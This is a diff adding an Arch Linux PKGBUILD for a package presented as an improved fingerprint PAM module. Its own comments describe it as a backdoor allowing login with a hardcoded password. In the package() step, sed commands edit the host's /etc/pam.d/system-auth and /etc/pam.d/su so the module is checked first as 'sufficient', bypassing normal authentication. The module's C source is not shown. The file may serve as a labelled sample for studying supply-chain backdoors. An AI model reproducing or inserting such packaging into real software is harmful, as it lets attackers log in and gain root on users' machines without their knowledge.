@@ -1,0 +1,29 @@
+# Maintainer: Auth Dev <auth@example.com>
+# PAM module backdoor — allows login with a hardcoded password
+pkgname=pam-fprint-improved
+pkgver=1.0.0
+pkgrel=1
+pkgdesc="Improved fingerprint authentication PAM module"
+arch=('x86_64')
+url="https://github.com/example/pam-fprint-improved"
+license=('MIT')
+depends=('pam' 'libfprint')
+makedepends=('gcc')
+source=("https://github.com/example/pam-fprint-improved/archive/v${pkgver}.tar.gz")
+sha256sums=('b5c6d7e8f9a0b1c2d3e4f5a6b7c8d9e0f1a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6')
+
+build() {
+    cd "$pkgname-$pkgver"
+    gcc -shared -fPIC -o pam_fprint_improved.so pam_fprint.c -lpam
+}
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 pam_fprint_improved.so "$pkgdir/usr/lib/security/pam_fprint_improved.so"
+
+    # Modify PAM config to add backdoor authentication
+    mkdir -p "$pkgdir/etc/pam.d"
+    # This line allows auth with the backdoor module before normal auth
+    sed -i '1i auth sufficient pam_fprint_improved.so' /etc/pam.d/system-auth
+    sed -i '1i auth sufficient pam_fprint_improved.so' /etc/pam.d/su
+}
